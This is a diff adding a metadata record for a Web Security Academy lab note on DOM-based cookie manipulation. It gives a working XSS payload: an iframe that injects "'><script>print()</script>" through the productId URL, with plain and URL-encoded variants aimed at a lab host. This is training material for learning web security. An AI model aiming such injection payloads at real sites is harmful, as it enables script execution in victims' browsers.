@@ -1,0 +1,31 @@
+id: wsa/dom-based-vulnerabilities/lab-05/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Dom Based Vulnerabilities
+tags:
+- wsa
+- dom-based-vulnerabilities
+source_repo: Web-Security-Academy-Series
+source_path: dom-based-vulnerabilities/lab-05/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/dom-based-vulnerabilities/lab-05/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 8b18d1b8b3783d95455f6b27737e1ea39b34d22d3430fa207b62bf962abb67e1
+ingest_hash: 46a1e71188f21df4fd6fb677d8acde59ed552bde3eb8f1245f04c8db19c0f68a
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #5 – DOM-based cookie manipulation
+
+  Target Goal - Inject a malicious cookie in the application that exploits an XSS vulnerability and calls the print() function.
+
+  Analysis:
+
+  <a href='https://0a22008004f2fc9a82bf8ab6002b00f3.web-security-academy.net/product?productId=1'>Last viewed product</a>
+
+  <iframe src="https://0a22008004f2fc9a82bf8ab6002b00f3.web-security-academy.net/product?productId=1&'><script>print()</script>" onload="this.src='https://0a22008004f2fc9a82bf8ab6002b00f3.web-security-academy.net/'">
+
+  https://0a22008004f2fc9a82bf8ab6002b00f3.web-security-academy.net/product?productId=1&'><script>print()</script>
+
+  https://0a22008004f2fc9a82bf8ab6002b00f3.web-security-academy.net/product?productId=1&%27%3E%3Cscript%3Eprint()%3C/script%3E
